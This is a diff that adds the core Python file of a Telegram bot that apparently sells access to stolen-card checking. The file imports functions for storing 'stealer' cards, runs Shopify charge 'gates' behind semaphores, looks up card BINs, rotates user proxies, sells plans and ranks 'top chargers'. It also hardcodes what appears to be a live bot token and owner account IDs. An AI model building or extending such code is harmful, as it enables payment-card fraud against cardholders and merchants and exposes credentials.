@@ -1,0 +1,5749 @@
+import asyncio
+import html
+import io
+import json
+import logging
+import math
+import os
+import random
+import sys
+import re
+import tempfile
+import time
+import weakref
+from collections import Counter
+from urllib import request as _url_request, error as _url_error, parse as _url_parse
+
+import aiohttp
+from aiogram import Bot, Dispatcher, executor, types
+from aiogram.utils.exceptions import (
+    MessageNotModified, MessageToEditNotFound, InvalidQueryID, RetryAfter,
+)
+from aiogram.contrib.fsm_storage.memory import MemoryStorage
+from aiogram.dispatcher import FSMContext
+from aiogram.dispatcher.filters.state import State, StatesGroup
+from aiogram.dispatcher.middlewares import BaseMiddleware
+from aiogram.dispatcher.handler import CancelHandler
+
+from database import (
+    init_db, get_all_plans, get_plan, save_plan, delete_plan, set_plan_gate,
+    generate_key, redeem_key, get_premium, save_premium, delete_premium,
+    get_all_premium,
+    premium_payload_from_plan, KEY_PREFIX,
+    record_charge, get_top_chargers, get_user_charges,
+    db_get_setting, db_set_setting,
+    db_get_user_proxies, db_add_user_proxy, db_remove_user_proxy,
+    save_stealer_card, save_stealer_cards_bulk, get_stealer_cards, get_stealer_count,
+    get_settings, set_setting,
+    create_order, get_order, update_order_status,
+    is_spoiler_enabled, set_spoiler,
+    describe_state,
+    DUMP_VERSION, dump_all_to_dict, restore_all_from_dict,
+)
+
+import concurrent.futures
+import functools
+
+# ── Config ────────────────────────────────────────────────────────────────────
+BOT_TOKEN = os.environ.get("BOT_TOKEN", "8680019105:AAEunHjSrbNFc8ch0fehs6aoCRnceK-OoMg")
+OWNER_ID = int(os.environ.get("OWNER_ID", "8293845504"))
+# Extra owners share every owner-only power; OWNER_ID stays the primary account
+# that receives the shop/feedback notifications.
+EXTRA_OWNER_IDS = frozenset({5248903529})
+OWNER_IDS = frozenset({OWNER_ID}) | EXTRA_OWNER_IDS
+
+
+def _is_owner(user_id) -> bool:
+    """True for OWNER_ID and every EXTRA_OWNER_IDS entry."""
+    try:
+        return int(user_id) in OWNER_IDS
+    except (TypeError, ValueError):
+        return False
+
+ALLOWED_GROUP = -1003276323757
+REQUIRED_CHANNEL = -1001925618643
+GROUP_JOIN_LINK = "https://t.me/+B_8Nt6N6T39jMzM9"
+CHANNEL_JOIN_LINK = "https://t.me/+os1YSvHHF71jZWVl"
+
+# Heavy gate checks occupy a worker thread for their whole HTTP round-trip
+# (seconds to minutes). They must not share an executor queue with short DB/file
+# calls: once a shared queue fills, the event loop remains alive but every user
+# interaction waits behind old gate jobs. Separate executors provide real control-
+# plane isolation, while global and per-gate semaphores bound heavy concurrency.
+_THREAD_POOL_SIZE = int(os.getenv("THREAD_POOL_SIZE", "200"))
+_HEAVY_MAX = int(os.getenv("HEAVY_MAX", "160"))
+_FAST_POOL_SIZE = int(os.getenv(
+    "FAST_THREAD_POOL_SIZE", str(max(16, _THREAD_POOL_SIZE - _HEAVY_MAX))
+))
+_HEAVY_POOL_SIZE = int(os.getenv("HEAVY_THREAD_POOL_SIZE", str(_HEAVY_MAX)))
+_PROGRESS_EDIT_INTERVAL = float(os.getenv("PROGRESS_EDIT_INTERVAL", "1.0"))
+_PROGRESS_EDITS_PER_SECOND = float(os.getenv("PROGRESS_EDITS_PER_SECOND", "20"))
+_PROGRESS_EDIT_TIMEOUT = float(os.getenv("PROGRESS_EDIT_TIMEOUT", "5"))
+_next_progress_edit = 0.0
+# How long a gate call may sit in the semaphore queue before it is reported as
+# "busy". This must stay well below the caller's own timeout budget, otherwise
+# queued work is reported as an engine timeout although it never ran.
+_HEAVY_QUEUE_TIMEOUT = float(os.getenv("HEAVY_QUEUE_TIMEOUT", "300"))
+# Telegram Bot API is the hard wall at scale: retry flood-waits instead of
+# dropping final messages, and cap in-flight requests so one burst cannot open
+# hundreds of sockets.
+_API_MAX_INFLIGHT = int(os.getenv("API_MAX_INFLIGHT", "64"))
+_API_RETRY_LIMIT = int(os.getenv("API_RETRY_LIMIT", "3"))
+
+def _claim_progress_edit_slot() -> bool:
+    """Non-blocking process-wide budget for disposable progress messages.
+
+    Telegram applies bot-wide limits. Queueing stale progress edits behind that
+    limit makes final messages and commands look frozen, so overload is
+    deliberately coalesced by dropping intermediate refreshes.
+    """
+    global _next_progress_edit
+    if _PROGRESS_EDITS_PER_SECOND <= 0:
+        return True
+    now = time.monotonic()
+    if now < _next_progress_edit:
+        return False
+    _next_progress_edit = now + (1.0 / _PROGRESS_EDITS_PER_SECOND)
+    return True
+
+# Separate pools keep short DB/file work responsive while gate threads are busy.
+# The fast pool is installed on the running loop; gate work always targets the
+# heavy pool explicitly.
+_FAST_WORKER_POOL = concurrent.futures.ThreadPoolExecutor(
+    max_workers=_FAST_POOL_SIZE, thread_name_prefix="fast"
+)
+_HEAVY_WORKER_POOL = concurrent.futures.ThreadPoolExecutor(
+    max_workers=_HEAVY_POOL_SIZE, thread_name_prefix="gate"
+)
+
+def _install_worker_pool(loop: asyncio.AbstractEventLoop) -> None:
+    # DB, file and short helper calls use the default executor. Gate calls are
+    # submitted explicitly to _HEAVY_WORKER_POOL, so a gate backlog can never
+    # get ahead of latency-sensitive DB work in the same FIFO executor queue.
+    loop.set_default_executor(_FAST_WORKER_POOL)
+
+async def _run_heavy_thread(func, *args, **kwargs):
+    loop = asyncio.get_running_loop()
+    call = functools.partial(func, *args, **kwargs)
+    return await loop.run_in_executor(_HEAVY_WORKER_POOL, call)
+
+# Global concurrency limiter for heavy gate checks. Created lazily on first use so
+# it binds to the running event loop.
+_heavy_sem: asyncio.Semaphore | None = None
+
+def _get_heavy_sem() -> asyncio.Semaphore:
+    global _heavy_sem
+    if _heavy_sem is None:
+        _heavy_sem = asyncio.Semaphore(_HEAVY_MAX)
+    return _heavy_sem
+
+async def _heavy(func, *args, **kwargs):
+    """Run a blocking gate-check function in a worker thread, bounded by the global
+    heavy-op semaphore so long checks never starve DB/UI work of threads. No
+    per-gate isolation — use `_heavy_gate(gate, ...)` for gate-tagged calls so
+    one noisy gate cannot monopolise the global pool."""
+    async with _get_heavy_sem():
+        return await _run_heavy_thread(func, *args, **kwargs)
+
+# ── Per-gate load balancer + user-cancel (ported from jsxchk/Bot) ────────────
+# Two-tier caps: a per-gate semaphore *below* the global heavy semaphore.
+# One saturated gate takes at most _DEFAULT_GATE_MAX slots; the rest of the
+# global heavy pool stays available for other gates. DB/UI work is isolated in
+# the separate fast executor above.
+_DEFAULT_GATE_MAX = int(os.getenv("GATE_MAX", "80"))
+_GATE_MAX_OVERRIDES: dict[str, int] = {
+    # tighten per gate if it needs stricter concurrency than default
+    # example: "paypal": 3,
+    "bin": 40,
+}
+_gate_sems: dict[str, asyncio.Semaphore] = {}
+_draining_heavy_tasks: set[asyncio.Task] = set()
+
+def _get_gate_sem(gate: str) -> asyncio.Semaphore:
+    sem = _gate_sems.get(gate)
+    if sem is None:
+        limit = _GATE_MAX_OVERRIDES.get(gate, _DEFAULT_GATE_MAX)
+        sem = asyncio.Semaphore(limit)
+        _gate_sems[gate] = sem
+    return sem
+
+async def _heavy_gate(gate: str, func, *args, **kwargs):
+    """Same as _heavy but adds a per-gate cap on top of the global cap. Acquires
+    gate sem first so gate saturation queues quickly without holding a global
+    slot; the global semaphore bounds total heavy resource use."""
+    async with _get_gate_sem(gate):
+        async with _get_heavy_sem():
+            return await _run_heavy_thread(func, *args, **kwargs)
+
+class HeavyQueueTimeout(Exception):
+    """No gate/global slot became available inside the queue budget.
+
+    Distinct from asyncio.TimeoutError on purpose: a check that never started
+    must not be reported as an engine timeout, and must not be retried three
+    times on top of an already saturated queue.
+    """
+
+
+async def _safe_heavy(gate: str, func, *args, timeout: float = 120.0,
+                      queue_timeout: float | None = None, **kwargs):
+    """Run a heavy call with separate queue and execution timeouts.
+
+    The queue wait is budgeted on its own. It used to share one 180s budget with
+    the HTTP round-trip, so on a loaded gate almost every check "timed out"
+    while still queued and the engine never saw it.
+
+    Python cannot terminate a function already running in a worker thread. The
+    shield keeps the semaphore-owning task alive until that thread truly exits,
+    so a timeout can never let repeated calls bypass the caps: the slots are
+    released by the done-callback, exactly once.
+    """
+    queue_budget = _HEAVY_QUEUE_TIMEOUT if queue_timeout is None else queue_timeout
+    gate_sem = _get_gate_sem(gate)
+    heavy_sem = _get_heavy_sem()
+
+    try:
+        await asyncio.wait_for(gate_sem.acquire(), timeout=queue_budget)
+    except asyncio.TimeoutError as exc:
+        raise HeavyQueueTimeout(
+            f"{gate} queue is busy (no free slot in {queue_budget:g}s)") from exc
+
+    try:
+        await asyncio.wait_for(heavy_sem.acquire(), timeout=queue_budget)
+    except asyncio.TimeoutError as exc:
+        gate_sem.release()
+        raise HeavyQueueTimeout(
+            f"{gate} queue is busy (global heavy cap reached)") from exc
+    except BaseException:
+        gate_sem.release()
+        raise
+
+    try:
+        task = asyncio.create_task(_run_heavy_thread(func, *args, **kwargs))
+    except BaseException:
+        heavy_sem.release()
+        gate_sem.release()
+        raise
+    _draining_heavy_tasks.add(task)
+
+    def _heavy_done(done: asyncio.Task) -> None:
+        _draining_heavy_tasks.discard(done)
+        if not done.cancelled():
+            try:
+                done.exception()
+            except Exception:
+                pass
+        heavy_sem.release()
+        gate_sem.release()
+
+    task.add_done_callback(_heavy_done)
+    return await asyncio.wait_for(asyncio.shield(task), timeout=timeout)
+
+# ── Proxy helpers ─────────────────────────────────────────────────────────────
+
+def get_user_proxies(user_id: int) -> list:
+    return db_get_user_proxies(user_id)
+
+def add_user_proxy(user_id: int, proxy: str) -> None:
+    db_add_user_proxy(user_id, proxy)
+
+def remove_user_proxy(user_id: int, proxy: str | None = None) -> bool:
+    db_remove_user_proxy(user_id, proxy)
+    return True
+
+def format_proxy(proxy: str) -> str | None:
+    if not proxy:
+        return None
+    parts = proxy.split(":")
+    if len(parts) == 4:
+        return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+    if len(parts) == 2:
+        return f"http://{parts[0]}:{parts[1]}"
+    return None
+
+async def validate_proxy(proxy_str: str) -> dict:
+    result = {"proxy": proxy_str, "status": "Dead", "response_time": None, "ip": None, "error": None}
+    proxy_url = format_proxy(proxy_str)
+    if not proxy_url:
+        result["error"] = "Invalid format"
+        return result
+    try:
+        import time
+        start = time.perf_counter()
+        async with aiohttp.ClientSession() as s:
+            async with s.get(
+                "https://api.ipify.org?format=json",
+                proxy=proxy_url,
+                timeout=aiohttp.ClientTimeout(total=20),
+            ) as r:
+                elapsed = round((time.perf_counter() - start) * 1000, 2)
+                if r.status == 200:
+                    d = await r.json()
+                    result.update({"status": "Alive", "response_time": f"{elapsed}ms", "ip": d.get("ip", "")})
+    except asyncio.TimeoutError:
+        result["error"] = "Timeout"
+    except Exception as e:
+        result["error"] = str(e)[:50]
+    return result
+
+# ── BIN lookup helpers (/bin, /fbin) ──────────────────────────────────────────
+
+_BIN_CACHE: dict[str, tuple[dict, float]] = {}
+_BIN_INFLIGHT: dict[str, asyncio.Task] = {}
+_NEG_CACHE_TTL = 60.0
+# BIN lookup is a blocking urllib call (3 sources, 6s each). It must never run
+# in the fast pool: a few uncached BINs would occupy the DB/file threads and
+# freeze every handler behind them.
+_BIN_LOOKUP_TIMEOUT = float(os.getenv("BIN_LOOKUP_TIMEOUT", "40"))
+_BIN_QUEUE_TIMEOUT = float(os.getenv("BIN_QUEUE_TIMEOUT", "60"))
+
+def _extract_bin6(bin_template: str) -> str | None:
+    digits = "".join(ch for ch in (bin_template or "") if ch.isdigit())
+    if len(digits) < 6:
+        return None
+    return digits[:6]
+
+# BIN APIs return CLDR long names ("United States of America (the)"); the UI
+# shows a short, conventional name instead.
+_COUNTRY_NAME_FIXES = {
+    "united states of america": "United States",
+    "united states of america (the)": "United States",
+    "united states": "United States",
+    "united kingdom of great britain and northern ireland": "United Kingdom",
+    "united kingdom of great britain and northern ireland (the)": "United Kingdom",
+    "russian federation": "Russia",
+    "korea (the republic of)": "South Korea",
+    "republic of korea": "South Korea",
+    "korea (the democratic people's republic of)": "North Korea",
+    "iran (islamic republic of)": "Iran",
+    "viet nam": "Vietnam",
+    "czechia": "Czech Republic",
+    "türkiye": "Turkey",
+    "turkiye": "Turkey",
+    "syrian arab republic": "Syria",
+    "bolivia (plurinational state of)": "Bolivia",
+    "venezuela (bolivarian republic of)": "Venezuela",
+    "tanzania, united republic of": "Tanzania",
+    "moldova (the republic of)": "Moldova",
+    "lao people's democratic republic": "Laos",
+    "congo (the democratic republic of the)": "DR Congo",
+    "democratic republic of the congo": "DR Congo",
+    "taiwan (province of china)": "Taiwan",
+    "brunei darussalam": "Brunei",
+    "cabo verde": "Cape Verde",
+    "côte d'ivoire": "Ivory Coast",
+    "cote d'ivoire": "Ivory Coast",
+    "united arab emirates (the)": "United Arab Emirates",
+    "netherlands (the)": "Netherlands",
+    "philippines (the)": "Philippines",
+    "bahamas (the)": "Bahamas",
+    "gambia (the)": "Gambia",
+    "comoros (the)": "Comoros",
+    "niger (the)": "Niger",
+    "sudan (the)": "Sudan",
+    "republic of north macedonia": "North Macedonia",
+}
+
+def _clean_country_name(name: str) -> str:
+    raw = str(name or "").strip()
+    if not raw:
+        return raw
+    fixed = _COUNTRY_NAME_FIXES.get(raw.lower())
+    if fixed:
+        return fixed
+    # Generic fallback for any other "... (the)" form.
+    cleaned = re.sub(r"\s*\(the\)\s*$", "", raw, flags=re.I)
+    cleaned = re.sub(r"\s*\(the\s+", " (", cleaned, flags=re.I)
+    cleaned = re.sub(r"^the\s+", "", cleaned, flags=re.I).strip()
+    return _COUNTRY_NAME_FIXES.get(cleaned.lower(), cleaned)
+
+def _extract_country_code(d: dict) -> str:
+    for k in ("country_code", "countryCode", "CountryCode", "iso_code2", "ISO", "iso"):
+        val = d.get(k)
+        if not val or not isinstance(val, str):
+            continue
+        c = re.sub(r"[^A-Za-z]", "", val).upper()
+        if len(c) == 2:
+            return c
+    country = d.get("country")
+    if isinstance(country, str) and len(country) == 2:
+        c = country.upper()
+        if re.match(r"^[A-Z]{2}$", c):
+            return c
+    if isinstance(country, dict):
+        a2 = country.get("alpha2") or country.get("A2")
+        if isinstance(a2, str):
+            c = re.sub(r"[^A-Za-z]", "", a2).upper()
+            if len(c) == 2:
+                return c
+    nested = d.get("Country")
+    if isinstance(nested, dict):
+        a2 = nested.get("A2")
+        if isinstance(a2, str):
+            c = re.sub(r"[^A-Za-z]", "", a2).upper()
+            if len(c) == 2:
+                return c
+    return ""
+
+def _fetch_bin_sync(bin6: str) -> dict:
+    sources = [
+        ("https://lookup.binlist.net/{bin}", "binlist"),
+        ("https://bins.antipublic.cc/bins/{bin}", "antipublic"),
+        ("https://data.handyapi.com/bin/{bin}", "handyapi"),
+    ]
+
+    headers = {"Accept-Version": "3", "User-Agent": "Mozilla/5.0"}
+    results: list[dict] = []
+    for url_tpl, source in sources:
+        req = _url_request.Request(url_tpl.format(bin=bin6), headers=headers)
+        try:
+            with _url_request.urlopen(req, timeout=6) as resp:
+                payload = resp.read().decode("utf-8", errors="ignore")
+                data = json.loads(payload)
+        except (_url_error.URLError, _url_error.HTTPError, TimeoutError, json.JSONDecodeError):
+            continue
+
+        if source == "binlist":
+            scheme = (data.get("scheme") or "Unknown").upper()
+            btype = data.get("type") or "Unknown"
+            bank = (data.get("bank") or {}).get("name") or "Unknown"
+            country_obj = data.get("country") or {}
+            country = country_obj.get("name") or "Unknown"
+            emoji = country_obj.get("emoji") or ""
+        elif source == "antipublic":
+            scheme = str(data.get("brand") or "Unknown").upper()
+            btype = data.get("type") or "Unknown"
+            bank = data.get("bank") or "Unknown"
+            country = data.get("country_name") or data.get("country") or "Unknown"
+            emoji = data.get("country_flag") or ""
+        else:
+            scheme = str(data.get("Scheme") or data.get("scheme") or "Unknown").upper()
+            btype = data.get("Type") or data.get("type") or "Unknown"
+            bank = data.get("Issuer") or data.get("bank") or "Unknown"
+            country = data.get("Country", {}).get("Name") if isinstance(data.get("Country"), dict) else (data.get("country") or "Unknown")
+            emoji = data.get("Country", {}).get("A2") if isinstance(data.get("Country"), dict) else ""
+
+        results.append({
+            "bin": bin6,
+            "scheme": scheme,
+            "type": btype,
+            "bank": bank,
+            "country": country,
+            "emoji": emoji or "",
+            "country_code": _extract_country_code(data),
+        })
+
+    if not results:
+        return {}
+
+    def _is_known(v: str) -> bool:
+        return bool(v and str(v).strip() and str(v).strip().lower() != "unknown")
+
+    merged = {
+        "bin": bin6,
+        "scheme": "Unknown",
+        "type": "Unknown",
+        "bank": "Unknown",
+        "country": "Unknown",
+        "emoji": "",
+        "country_code": "",
+    }
+
+    for key in ("scheme", "type", "bank", "country", "emoji", "country_code"):
+        for r in results:
+            if _is_known(r.get(key, "")):
+                merged[key] = r[key]
+                break
+
+    merged["country"] = _clean_country_name(merged["country"])
+    return merged
+
+async def lookup_bin_info(bin_template: str) -> dict:
+    bin6 = _extract_bin6(bin_template)
+    if not bin6:
+        return {}
+    cached = _BIN_CACHE.get(bin6)
+    if cached is not None:
+        info, ts = cached
+        if info or (time.monotonic() - ts) < _NEG_CACHE_TTL:
+            return info
+
+    # Collapse concurrent misses for the same BIN into one network fetch: a
+    # /msh run with `workers` cards from one bank used to fire that many
+    # identical 18-second lookups.
+    task = _BIN_INFLIGHT.get(bin6)
+    if task is None:
+        async def _fetch_and_cache() -> dict:
+            try:
+                info = await _safe_heavy(
+                    "bin", _fetch_bin_sync, bin6,
+                    timeout=_BIN_LOOKUP_TIMEOUT, queue_timeout=_BIN_QUEUE_TIMEOUT)
+            except Exception:
+                info = {}
+            _BIN_CACHE[bin6] = (info, time.monotonic())
+            return info
+
+        task = asyncio.create_task(_fetch_and_cache())
+        _BIN_INFLIGHT[bin6] = task
+
+        def _bin_done(done: asyncio.Task) -> None:
+            if _BIN_INFLIGHT.get(bin6) is done:
+                _BIN_INFLIGHT.pop(bin6, None)
+
+        task.add_done_callback(_bin_done)
+
+    return await asyncio.shield(task)
+
+logging.basicConfig(
+    level=logging.WARNING,
+    format="%(asctime)s - %(name)s - %(levelname)s - %(message)s",
+)
+logger = logging.getLogger(__name__)
+logger.setLevel(logging.INFO)
+
+E_LOADING = '<tg-emoji emoji-id="5303040337059543238">⏳</tg-emoji>'
+E_OK      = '<tg-emoji emoji-id="5260726538302660868">✅</tg-emoji>'
+E_FAIL    = '<tg-emoji emoji-id="5260342697075416641">❌</tg-emoji>'
+E_WARN    = '<tg-emoji emoji-id="5258165702707125574">⚠️</tg-emoji>'
+E_BOLT    = '<tg-emoji emoji-id="5296587908906511469">⚡</tg-emoji>'
+E_STAR    = '<tg-emoji emoji-id="5359719332542718652">⭐</tg-emoji>'
+E_SPARKLE = '<tg-emoji emoji-id="5373346752671804066">✨</tg-emoji>'
+E_CAPTCHA = '<tg-emoji emoji-id="5134452506935427991">🔒</tg-emoji>'
+E_ALERT   = '<tg-emoji emoji-id="5258382581375723416">❗️</tg-emoji>'
+E_SKULL   = '<tg-emoji emoji-id="5343978724079467577">💀</tg-emoji>'
+E_SIREN   = '<tg-emoji emoji-id="5120722716260828125">🚨</tg-emoji>'
+E_GHOST   = '<tg-emoji emoji-id="4916016466035213359">👻</tg-emoji>'
+E_SPARK   = '<tg-emoji emoji-id="5104960787579929462">✨</tg-emoji>'
+E_MEDAL   = '<tg-emoji emoji-id="5444931419270839381">🏅</tg-emoji>'
+E_UP      = '<tg-emoji emoji-id="5444988177263654261">⬆️</tg-emoji>'
+E_GATE    = '<tg-emoji emoji-id="5445388803223091254">⚡️</tg-emoji>'
+E_HIT_OK  = '<tg-emoji emoji-id="5123163417326126159">✅</tg-emoji>'
+E_HIT_BAD = '<tg-emoji emoji-id="5121063440311386962">❌</tg-emoji>'
+E_VERIFIED = '<tg-emoji emoji-id="5357069174512303778">✅</tg-emoji>'
+E_CHECKING = '<tg-emoji emoji-id="5445385947069838800">🔲</tg-emoji>'
+E_MASS    = '<tg-emoji emoji-id="5118861066981344121">✅</tg-emoji>'
+E_REDEEM  = '<tg-emoji emoji-id="5445350109862720603">➡️</tg-emoji>'
+E_BLOCK   = '<tg-emoji emoji-id="5447647474984449520">🚫</tg-emoji>'
+E_PLAN_OK = '<tg-emoji emoji-id="4916036072560919511">✅</tg-emoji>'
+E_CODES   = '<tg-emoji emoji-id="5307554373457440075">💎</tg-emoji>'
+E_REDEEM_OK = '<tg-emoji emoji-id="5447242579827523388">✔️</tg-emoji>'
+E_ARROW   = '<tg-emoji emoji-id="5296587908906511469">⚡</tg-emoji>'
+SEP = "━━━━━━━━━━━━━━━━━━━━"
+
+# ── UI kit ────────────────────────────────────────────────────────────────────
+# Telegram renders proportional text, so nothing here pads with spaces. Values
+# that must line up (cards, BINs, ids, wallet addresses, counts) go in <code>.
+DIV = "───────────────"          # inner rule, lighter than SEP
+TAB = "  "                        # label → value gap, two spaces, never more
+
+# Sans-serif bold for labels/titles. Sections written with plain ASCII labels
+# ("Total", "Merchant") render exactly like the hand-written bold-unicode ones,
+# so the type system stays consistent without touching every message string.
+_SB = {}
+for _i, _ch in enumerate("ABCDEFGHIJKLMNOPQRSTUVWXYZ"):
+    _SB[_ch] = chr(0x1D5D4 + _i)
+for _i, _ch in enumerate("abcdefghijklmnopqrstuvwxyz"):
+    _SB[_ch] = chr(0x1D5EE + _i)
+for _i, _ch in enumerate("0123456789"):
+    _SB[_ch] = chr(0x1D7EC + _i)
+del _i, _ch
+
+def _sb(text: str) -> str:
+    return "".join(_SB.get(c, c) for c in str(text))
+
+E_USER    = '<tg-emoji emoji-id="5260399854500191689">👤</tg-emoji>'
+E_GEAR    = '<tg-emoji emoji-id="5447611706496808621">⚙️</tg-emoji>'
+E_TOOLS   = '<tg-emoji emoji-id="5445347129155419150">⚙️</tg-emoji>'
+E_ROCKET  = '<tg-emoji emoji-id="5373346752671804066">🚀</tg-emoji>'
+E_CROWN   = '<tg-emoji emoji-id="5249273776079640466">👑</tg-emoji>'
+E_BACK    = '<tg-emoji emoji-id="5445408306669582934">↩️</tg-emoji>'
+E_EXIT    = '<tg-emoji emoji-id="4915853119839011973">🚪</tg-emoji>'
+E_SHIELD  = '<tg-emoji emoji-id="5134452506935427991">🛡</tg-emoji>'
+E_DOT_OFF = '<tg-emoji emoji-id="5260342697075416641">🔴</tg-emoji>'
+E_DRAGON  = '<tg-emoji emoji-id="4904742417401381633">🐉</tg-emoji>'
+E_MOUSE   = '<tg-emoji emoji-id="4916105371858240403">🖱️</tg-emoji>'
+E_CHECK   = '<tg-emoji emoji-id="4915791289489818259">✅</tg-emoji>'
+E_HEART   = '<tg-emoji emoji-id="5411294854611223115">❤️‍🩹</tg-emoji>'
+E_DIAMOND = '<tg-emoji emoji-id="5280962371207077415">💎</tg-emoji>'
+E_GATES_D = '<tg-emoji emoji-id="5767209624675553166">💎</tg-emoji>'
+E_RESP_D  = '<tg-emoji emoji-id="5771593652413406290">💎</tg-emoji>'
+E_RESP_INSUFF = '<tg-emoji emoji-id="5769454896138949400">💎</tg-emoji>'
+
+# Mass-result file titles (ids supplied by the owner).
+E_MSH_FULL    = '<tg-emoji emoji-id="5891216553260617496">💎</tg-emoji>'
+E_MSH_CHARGED = '<tg-emoji emoji-id="5890886540858494906">💎</tg-emoji>'
+E_SPEED   = '<tg-emoji emoji-id="5085022089103016925">⚡️</tg-emoji>'
+E_STAR_S  = '<tg-emoji emoji-id="5267500801240092311">⭐</tg-emoji>'
+E_LIGHTNING = '<tg-emoji emoji-id="5323761960829862762">⚡️</tg-emoji>'
+
+def ui_head(title: str, emoji: str = "") -> str:
+    """Page header: bold title, optional icon, heavy rule."""
+    title = _sb(title)
+    return f'<b>{title}</b> {emoji}\n{SEP}' if emoji else f'<b>{title}</b>\n{SEP}'
+
+def ui_section(title: str, emoji: str = "") -> str:
+    """Block title inside a page."""
+    title = _sb(title)
+    return f'{emoji} <b>{title}</b>' if emoji else f'<b>{title}</b>'
+
+def ui_kv(label: str, value, mono: bool = True, emoji: str = "") -> str:
+    """One row. Mono by default — this is where cards, BINs and ids belong."""
+    val = f'<code>{html.escape(str(value))}</code>' if mono else str(value)
+    pre = f'{emoji} ' if emoji else ''
+    return f'{pre}<b>{_sb(label)}</b>{TAB}{val}'
+
+def ui_cmd(cmd: str, desc: str) -> str:
+    """Command row: mono command, plain description."""
+    return f'<code>{cmd}</code>{TAB}{desc}'
+
+def ui_note(text: str) -> str:
+    # Plain text on purpose: the UI does not use italics anywhere.
+    return str(text)
+
+_NO_PLAN_MSG = (
+    f"{ui_head('𝗔𝗰𝗰𝗲𝘀𝘀 𝗗𝗲𝗻𝗶𝗲𝗱', E_ALERT)}\n\n"
+    f'<b>You do not have an active plan buy a plan from bot or contact '
+    f'<a href="https://t.me/mod_by_kamal">Ｋａｍａｌ</a> {E_SKULL}</b>'
+)
+
+async def _require_plan(message: types.Message) -> bool:
+    uid = message.from_user.id
+    if await _is_staff(uid):
+        return True
+    pdata = await asyncio.to_thread(get_premium, uid)
+    if pdata and pdata.get("expiry", 0) > time.time():
+        return True
+    await message.reply(_NO_PLAN_MSG, parse_mode="HTML")
+    return False
+
+# ── Admins (staff the owner grants) ─────────────────────────────────────────
+# A JSON id list in bot_settings (30s TTL cached, same as sys_proxies). Admins
+# may run the key/plan/user commands; the bot toggle, broadcast, proxies,
+# export/import, plan editor and shop approvals stay owner-only.
+def _get_admins() -> list[int]:
+    raw = db_get_setting("admins")
+    if not raw:
+        return []
+    try:
+        return [int(x) for x in json.loads(raw)]
+    except (json.JSONDecodeError, TypeError, ValueError):
+        return []
+
+def _set_admins(ids: list[int]):
+    db_set_setting("admins", json.dumps(ids))
+
+async def _is_staff(uid: int) -> bool:
+    return _is_owner(uid) or uid in await asyncio.to_thread(_get_admins)
+
+# ── Per-plan gate toggles ───────────────────────────────────────────────────
+# Central registry of toggleable gates (key → display label). Plans store a
+# JSON `gates` dict; a missing key means enabled. Adding a new gate = one entry
+# here + one `_gate_allowed(...)` call in its handler.
+_GATES = {
+    "sh":  "𝗦𝗵𝗼𝗽𝗶𝗳𝘆",
+    "msh": "𝗠𝗮𝘀𝘀 𝗦𝗵𝗼𝗽𝗶𝗳𝘆",
+}
+
+async def _gate_allowed(message: types.Message, gate: str) -> bool:
+    """Check whether the user's plan has `gate` enabled; reply + False if not.
+
+    Fails open on missing/legacy data so old plans and DB hiccups never lock
+    paying users out. Staff always allowed (mirrors _require_plan).
+    """
+    uid = message.from_user.id
+    if await _is_staff(uid):
+        return True
+    pdata = await asyncio.to_thread(get_premium, uid)
+    if not pdata:
+        return True  # _require_plan already handles the no-plan case
+    plan_key = pdata.get("plan_key")
+    if not plan_key:
+        return True  # legacy record without plan_key — allow all
+    plan = await asyncio.to_thread(get_plan, plan_key)
+    if not plan:
+        return True
+    if (plan.get("gates") or {}).get(gate, True):
+        return True
+    plan_name = html.escape(str(pdata.get("plan") or plan.get("name") or "𝗬𝗼𝘂𝗿 𝗣𝗹𝗮𝗻"))
+    await message.reply(
+        f"{ui_head('𝗚𝗔𝗧𝗘 𝗟𝗢𝗖𝗞𝗘𝗗', E_CAPTCHA)}\n\n"
+        f"{ui_note('This gate requires a higher plan than')} <b>{plan_name}</b>\n"
+        f"{ui_note('Upgrade from @nullpie')}",
+        parse_mode="HTML",
+    )
+    return False
+
+COUNTRY_FLAG_EMOJI_IDS = {
+    "🇦🇨": "5195460876697635325", "🇦🇩": "5195013852206499725",
+    "🇦🇪": "5197308485729030728", "🇦🇫": "5195062505596028018",
+    "🏳": "5195231834681673179", "🇦🇬": "5197708153910758014",
+    "🇦🇮": "5197409877021984812", "🇦🇱": "5195208229541413769",
+    "🇦🇲": "5195310157705283727", "🇦🇴": "5195172156111095420",
+    "🇦🇶": "5195260366149419186", "🇦🇷": "5197614867221087299",
+    "🇦🇸": "5195044715841489171", "🇦🇹": "5197425450573402357",
+    "🇦🇺": "5195232272768339588", "🇦🇼": "5197188020486313204",
+    "🇦🇽": "5195232272768339587", "🇦🇿": "5195179556339747743",
+    "🇧🇦": "5195078955320773137", "🇧🇧": "5195464072153304501",
+    "🇧🇩": "5197350563523627799", "🇧🇪": "5195322784909134010",
+    "🇧🇫": "5195144853003994206", "🇧🇬": "5195432813381321979",
+    "🇧🇭": "5195447558004048541", "🇧🇮": "5195231826091738884",
+    "🇧🇯": "5195283610512424823", "🇧🇱": "5197262598298436471",
+    "🇧🇲": "5197180401214329283", "🇧🇳": "5195324614565201048",
+    "🇧🇴": "5195286101593460436", "🇧🇶": "5197618401979172760",
+    "🇧🇷": "5195172465348739235", "🇧🇸": "5197464620675138373",
+    "🇧🇹": "5197162607164819300", "🇧🇻": "5195444134915115933",
+    "🇧🇼": "5195230056565212258", "🇧🇾": "5197648075908218234",
+    "🇧🇿": "5197470655104189125", "🇨🇦": "5195072731913161138",
+    "🇨🇨": "5197586279918765502", "🇨🇩": "5197475091805408230",
+    "🇨🇫": "5197205350679350409", "🇨🇬": "5197454952703754441",
+    "🇨🇭": "5195415470303382714", "🇨🇮": "5195257071909505308",
+    "🇨🇰": "5195233458179315545", "🇨🇱": "5194935662326877378",
+    "🇨🇲": "5195165636350740083", "🇨🇳": "5195237641477459275",
+    "🇨🇴": "5197336334296977844", "🇨🇵": "5194923443144919522",
+    "🇨🇷": "5197164870612583978", "🇨🇺": "5197353561410800395",
+    "🇨🇻": "5195001315196962775", "🇨🇼": "5195175458940944453",
+    "🇨🇽": "5197257865244475855", "🇨🇾": "5195413206855615718",
+    "🇨🇿": "5197584780975178286", "🇩🇪": "5194979964914534038",
+    "🇩🇬": "5197349485486833392", "🇩🇯": "5197348291485929591",
+    "🇩🇰": "5197373112101930300", "🇩🇲": "5197649686520956010",
+    "🇩🇴": "5194906280455604706", "🇩🇿": "5197194875254113930",
+    "🇪🇦": "5195081970387815916", "🇪🇨": "5194914440893469722",
+    "🇪🇪": "5197504134374268925", "🇪🇬": "5195089039903988470",
